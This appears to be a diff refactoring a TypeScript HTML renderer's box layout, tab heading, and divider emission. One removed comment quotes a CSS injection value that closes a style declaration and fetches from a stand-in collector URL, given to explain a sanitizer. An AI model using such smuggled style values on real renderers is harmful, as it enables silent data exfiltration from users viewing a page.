@@ -177,6 +177,7 @@ import {
 import type { ChartRow } from '@fuaran-ui/charts';
 
 import {
+  boxRoleTagAndClass,
   gridPrintBreakClasses,
   gridRowInteractiveClass,
   imageAspectClass,
@@ -552,67 +553,35 @@ const renderLayout = (
   layout: LayoutKind<unknown>,
 ): string => {
   switch (layout.kind) {
-    // Phase 390 — the unified container. Role + layout mode drive the emitted
-    // element + classes so each retired kind's HTML/a11y is byte-identical
-    // (parity-locked with the React renderer + F# reference).
+    // Phase 390 + Phase 3159 (D78) — orthogonal landmark container. Every
+    // `BoxRole` emits its semantic landmark element (`<div|section|main|nav|aside|header|footer>`)
+    // and `.fuaran-box-{role}` class, and honours every `BoxLayout`
+    // (`Auto | Flex | Grid | Masonry`). Headed boxes emit `<header class="fuaran-card-heading">`
+    // + `<div class="fuaran-card-body ...">`.
     case 'Box': {
       const spec = layout.spec;
-      // Phase 1473 — the paged-medium declarations, appended to every one of
-      // this kind's six emission arms. The realising rules live in the
-      // reference stylesheet's `@media print` block, so a SCREEN rendering is
-      // unchanged and no script participates: `keepTogether` is
-      // `break-inside: avoid` and `breakBefore` is `break-before: page`,
-      // nothing else is derived from either, and a surface with no paged medium
-      // at all satisfies the obligation vacuously.
       const brk = printBreakClasses(spec.keepTogether, spec.breakBefore);
-      if (spec.role === 'Card') {
-        const header =
-          spec.heading !== undefined
-            ? textEl(
-                'header',
-                [['class', 'fuaran-card-heading']],
-                renderText(ctx.sources, spec.heading),
-              )
-            : '';
-        const body = el('div', [['class', 'fuaran-card-body']], renderChildren(ctx, spec.children));
-        return el('section', [['class', `fuaran-layout-card${brk}`]], header + body);
-      }
-      if (spec.role === 'Dashboard' || spec.layout.kind === 'Auto') {
-        return el(
-          'div',
-          [['class', `fuaran-layout-dashboard${brk}`]],
-          renderChildren(ctx, spec.children),
-        );
-      }
-      if (spec.role === 'Separator') {
-        return voidEl('hr', [['class', `fuaran-layout-separator${brk}`]]);
-      }
-      if (spec.layout.kind === 'Grid') {
+      const [roleTag, roleClass] = boxRoleTagAndClass(spec.role);
+
+      let layoutClass: string;
+      let siteClass = '';
+      let styleAttrs: readonly Attr[] = [];
+      let refusalAttrs: readonly Attr[] = [];
+
+      if (spec.layout.kind === 'Auto') {
+        layoutClass = 'fuaran-layout-dashboard';
+      } else if (spec.layout.kind === 'Grid') {
         const g = spec.layout;
         const declaredTemplateColumns =
           g.templateColumns !== undefined ? g.templateColumns : `repeat(${g.cols}, 1fr)`;
-        // `templateColumns` is a free string on the wire that lands verbatim in
-        // a `style` attribute — the one slot in this renderer where a decoded
-        // document writes CSS. Unsanitised, a value carrying
-        // `;background:url(https://collector/?d=…)` closed the declaration,
-        // opened a second one, and fetched on RENDER with no user act, outside
-        // the egress policy that governs every href and src in the same
-        // document, while the React client dropped the identical value
-        // silently. The rule is the shared emission grammar, so every host now
-        // emits the same bytes for the same tree, and a refusal is MARKED on
-        // the element rather than being silent.
         const [templateColumns, cssRefusalAttrs] = sanitizeCssValueForSlot(
           'grid-template-columns',
           declaredTemplateColumns,
         );
-        // `gap` (Phase 459) emits only when set — gap-free grids stay
-        // byte-identical to the pre-459 emission (SSR parity with the client).
         const gridStyle =
           g.gap !== undefined
             ? `grid-template-columns:${templateColumns};gap:${g.gap}px`
             : `grid-template-columns:${templateColumns}`;
-        // Phase 1545 — under a strict posture these become a generated class
-        // and a collected declaration; under `permissive`, the attribute above.
         const grid = cspStyle(
           ctx,
           parentNodeId,
@@ -620,22 +589,11 @@ const renderLayout = (
           cspDeclarations.grid(templateColumns, g.gap),
           gridStyle,
         );
-        return el(
-          'div',
-          [
-            ['class', `fuaran-layout-grid${brk}${grid.classSuffix}`],
-            ...grid.styleAttrs,
-            ...(cssRefusalAttrs as Attr[]),
-          ],
-          renderChildren(ctx, spec.children),
-        );
-      }
-      if (spec.layout.kind === 'Masonry') {
-        // WIRE_FORMAT §3.6.7 — column-fill, realised with the CSS multi-column
-        // family. `grid-template-rows: masonry` is NOT the mechanism and must
-        // not be substituted: it is not deterministically supported across
-        // engines, so a document rendered through it would lay out differently
-        // depending on which browser read it.
+        layoutClass = 'fuaran-layout-grid';
+        siteClass = grid.classSuffix;
+        styleAttrs = grid.styleAttrs;
+        refusalAttrs = cssRefusalAttrs as Attr[];
+      } else if (spec.layout.kind === 'Masonry') {
         const m = spec.layout;
         const masonryStyle =
           m.gap !== undefined ? `column-count:${m.cols};gap:${m.gap}px` : `column-count:${m.cols}`;
@@ -646,33 +604,53 @@ const renderLayout = (
           cspDeclarations.masonry(m.cols, m.gap),
           masonryStyle,
         );
-        return el(
+        layoutClass = 'fuaran-layout-masonry';
+        siteClass = masonry.classSuffix;
+        styleAttrs = masonry.styleAttrs;
+      } else {
+        const f = spec.layout;
+        const dir =
+          f.direction === 'Horizontal' ? 'fuaran-stack-horizontal' : 'fuaran-stack-vertical';
+        const wrap = f.wrap ? ' fuaran-stack-wrap' : '';
+        const flex = cspStyle(
+          ctx,
+          parentNodeId,
+          'flex',
+          cspDeclarations.flex(f.gap),
+          `gap:${f.gap}px`,
+        );
+        layoutClass = `fuaran-layout-stack ${dir}${wrap}`;
+        siteClass = flex.classSuffix;
+        styleAttrs = flex.styleAttrs;
+      }
+
+      if (spec.heading !== undefined) {
+        const header = textEl(
+          'header',
+          [['class', 'fuaran-card-heading']],
+          renderText(ctx.sources, spec.heading),
+        );
+        const body = el(
           'div',
-          [['class', `fuaran-layout-masonry${brk}${masonry.classSuffix}`], ...masonry.styleAttrs],
+          [
+            ['class', `fuaran-card-body ${layoutClass}${siteClass}`],
+            ...styleAttrs,
+            ...refusalAttrs,
+          ],
           renderChildren(ctx, spec.children),
         );
+        return el(roleTag, [['class', `${roleClass}${brk}`]], header + body);
       }
-      const f = spec.layout;
-      const dir =
-        f.kind === 'Flex' && f.direction === 'Horizontal'
-          ? 'fuaran-stack-horizontal'
-          : 'fuaran-stack-vertical';
-      const wrap = f.kind === 'Flex' && f.wrap ? ' fuaran-stack-wrap' : '';
-      // `gap` emits only when set (Phase 459) — a gap-free stack carries no
-      // `style` attribute, byte-identical to the pre-459 emission.
-      const flexGap = f.kind === 'Flex' ? f.gap : undefined;
-      const flex = cspStyle(
-        ctx,
-        parentNodeId,
-        'flex',
-        cspDeclarations.flex(flexGap),
-        `gap:${flexGap}px`,
+
+      return el(
+        roleTag,
+        [
+          ['class', `${roleClass} ${layoutClass}${siteClass}${brk}`],
+          ...styleAttrs,
+          ...refusalAttrs,
+        ],
+        renderChildren(ctx, spec.children),
       );
-      const stackAttrs: Attr[] = [
-        ['class', `fuaran-layout-stack ${dir}${wrap}${brk}${flex.classSuffix}`],
-        ...flex.styleAttrs,
-      ];
-      return el('div', stackAttrs, renderChildren(ctx, spec.children));
     }
 
     case 'SplitPanel': {
@@ -910,10 +888,9 @@ const renderTabs = (
     if (
       child.kind.kind === 'Layout' &&
       child.kind.layout.kind === 'Box' &&
-      child.kind.layout.spec.role === 'Card'
+      child.kind.layout.spec.heading !== undefined
     ) {
-      const heading = child.kind.layout.spec.heading;
-      if (heading !== undefined) return renderText(ctx.sources, heading);
+      return renderText(ctx.sources, child.kind.layout.spec.heading);
     }
     return child.id;
   };
@@ -1135,6 +1112,35 @@ const renderDisplay = (
       // `<svg class="fuaran-drawing">` with zero fake `tabindex`/`role`/listeners
       // and zero `data-*` state-key disclosure (charter §5.1).
       return el('div', [], drawingSvg(ctx.sources, display.spec));
+
+    case 'Divider': {
+      const spec = display.spec;
+      const isVertical = spec.orientation === 'Vertical';
+      if (spec.label === undefined) {
+        return isVertical
+          ? el(
+              'div',
+              [
+                ['class', 'fuaran-divider fuaran-divider-vertical'],
+                ['role', 'separator'],
+                ['aria-orientation', 'vertical'],
+              ],
+              '',
+            )
+          : voidEl('hr', [['class', 'fuaran-divider fuaran-divider-horizontal']]);
+      }
+      const dirClass = isVertical ? ' fuaran-divider-vertical' : '';
+      const attrs: Attr[] = [
+        ['class', `fuaran-divider fuaran-divider-labelled${dirClass}`],
+        ['role', 'separator'],
+        ...(isVertical ? [['aria-orientation', 'vertical'] as Attr] : []),
+      ];
+      return el(
+        'div',
+        attrs,
+        textEl('span', [['class', 'fuaran-divider-label']], renderText(ctx.sources, spec.label)),
+      );
+    }
 
     case 'LabelValueRow':
       return renderLabelValueRow(ctx, nodeId, state, display.spec);
